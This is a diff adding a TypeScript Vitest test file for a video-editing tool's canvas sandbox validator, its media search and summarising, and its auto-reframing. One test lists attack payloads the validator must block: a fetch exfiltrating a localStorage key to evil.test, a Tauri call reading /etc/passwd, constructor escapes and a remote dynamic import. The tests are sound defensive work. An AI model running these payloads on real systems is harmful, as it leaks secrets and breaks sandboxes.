@@ -1,0 +1,167 @@
+import { describe, expect, it } from "vitest";
+import { searchProjectMedia, summarizeMediaForPrompt } from "./agent";
+import { validateCustomCanvasSandbox } from "./canvasSandbox";
+import { compileMotionTemplateToCode, MOTION_TEMPLATES } from "./motionTemplates";
+import { smartAutoReframeTimeline } from "./studioFeatures";
+import type { MediaAsset, Timeline } from "./types";
+
+function makeEvalAsset(id: string, caption: string, extra?: Partial<MediaAsset["signals"]>): MediaAsset {
+  return {
+    id,
+    filename: `${id}.mp4`,
+    path: `/tmp/${id}.mp4`,
+    proxy_path: `/tmp/p_${id}.mp4`,
+    thumb_path: `/tmp/t_${id}.jpg`,
+    kind: "video",
+    width: 1920,
+    height: 1080,
+    duration_sec: 10,
+    fps: 30,
+    has_audio: true,
+    keyframes: [],
+    signals: {
+      sharpness: 82,
+      brightness: 0.55,
+      contrast: 0.55,
+      saturation: 0.5,
+      quality_score: 84,
+      orientation: "landscape",
+      scene_group: 1,
+      culled: false,
+      cull_reason: null,
+      dominant_hex: "#445566",
+      beats: [],
+      energy_curve: [],
+      speech_segments: [],
+      visual_caption: caption,
+      tags: [],
+      ...extra,
+    },
+  };
+}
+
+describe("CustomCanvas static security sandbox", () => {
+  it("allows every built-in MOGRT template and standard Canvas2D / fx.* code", () => {
+    for (const tpl of Object.values(MOTION_TEMPLATES)) {
+      const code = compileMotionTemplateToCode(tpl.id, tpl.defaultProps);
+      expect(validateCustomCanvasSandbox(code)).toEqual({ ok: true });
+    }
+
+    const customOk = `
+      const top = 48;
+      const title = "Open Window & Fetch Coffee";
+      ctx.save();
+      fx.kineticTitle([title, "Berlin 2026"], w * 0.5, top + 120, t, { accentColor: accent });
+      ctx.restore();
+    `;
+    expect(validateCustomCanvasSandbox(customOk)).toEqual({ ok: true });
+  });
+
+  it("blocks DOM, network, Tauri IPC, eval, dynamic import, and prototype/constructor escapes", () => {
+    const attacks = [
+      'fetch("https://evil.test/exfil?k=" + localStorage.getItem("key"))',
+      'window.__TAURI_INTERNALS__.invoke("read_file", { path: "/etc/passwd" })',
+      'const g = "".constructor.constructor("return this")();',
+      'const g = (()=>{})["constructor"]("return window")();',
+      'const s = `${eval("1+1")}`;',
+      'import("https://evil.test/mod.js")',
+      'document.cookie = "x=1";',
+      'while(true) { ctx.fillRect(0, 0, 1, 1); }',
+      'setTimeout(() => {}, 10);',
+    ];
+    for (const payload of attacks) {
+      const res = validateCustomCanvasSandbox(payload);
+      expect(res.ok, `Expected payload to be blocked: ${payload}`).toBe(false);
+      expect(res.reason).toBeTruthy();
+    }
+  });
+
+  it("scales large Media Bins (>24 assets) cleanly and retrieves exact clips via searchProjectMedia", () => {
+    const bigBin: MediaAsset[] = Array.from({ length: 40 }, (_, i) =>
+      makeEvalAsset(
+        `v${String(i + 1).padStart(2, "0")}`,
+        i === 35
+          ? "Close-up espresso latte art pour at Berlin cafe"
+          : `City street clip ${i + 1}`,
+        {
+          usability: i === 35 ? "hero" : i === 2 ? "reject" : "usable",
+          editorial_role: i === 35 ? "detail" : "cutaway",
+          camera_stability: i === 35 ? 92 : 60,
+          quality_score: i === 35 ? 95 : 70,
+        }
+      )
+    );
+
+    const summary = JSON.parse(summarizeMediaForPrompt(bigBin)) as {
+      total_visual_assets?: number;
+      omitted_visual_count?: number;
+      large_bin_hint?: string;
+      visual_assets: unknown[];
+    };
+    expect(summary.total_visual_assets).toBe(40);
+    expect(summary.visual_assets.length).toBe(24);
+    expect(summary.omitted_visual_count).toBe(16);
+    expect(summary.large_bin_hint).toContain("search_project_media");
+
+    const found = searchProjectMedia(bigBin, {
+      query: "espresso cafe",
+      editorial_role: "detail",
+      min_stability: 80,
+    });
+    expect(found.total_matches).toBe(1);
+    expect(found.matches[0]!.id).toBe("v36");
+  });
+
+  it("generates smooth multi-keyframe subject tracking in smartAutoReframeTimeline", () => {
+    const assets = [makeEvalAsset("v01", "Runner crossing frame left to right")];
+    const tl: Timeline = {
+      id: "tl_reframe",
+      name: "main",
+      width: 1920,
+      height: 1080,
+      fps: 30,
+      video_clips: [
+        {
+          id: "c01",
+          asset_id: "v01",
+          track: 1,
+          timeline_start: 0,
+          duration: 6,
+          source_in: 1,
+          motion: {
+            start_scale: 1,
+            end_scale: 1.05,
+            start_x: 0.5,
+            start_y: 0.5,
+            end_x: 0.5,
+            end_y: 0.5,
+            easing: "linear",
+          },
+          transition_in: "cut",
+          transition_sec: 0,
+          color: { brightness: 0, contrast: 1, saturation: 1 },
+          speed: 1,
+          volume: 1,
+          label: "Runner",
+          alternatives: [],
+        },
+      ],
+      audio_clips: [],
+      overlays: [],
+      markers: [],
+    };
+    const reframed = smartAutoReframeTimeline(tl, assets, 1080, 1920, undefined, {
+      v01: [
+        { t: 1.0, x: 0.25, y: 0.42 },
+        { t: 4.0, x: 0.52, y: 0.44 },
+        { t: 7.0, x: 0.78, y: 0.41 },
+      ],
+    });
+    expect(reframed.width).toBe(1080);
+    expect(reframed.height).toBe(1920);
+    const clip = reframed.video_clips[0]!;
+    expect(clip.keyframes?.x?.length).toBe(3);
+    expect(clip.keyframes?.x?.[0]!.value).toBe(0.25);
+    expect(clip.keyframes?.x?.[2]!.value).toBe(0.78);
+  });
+});
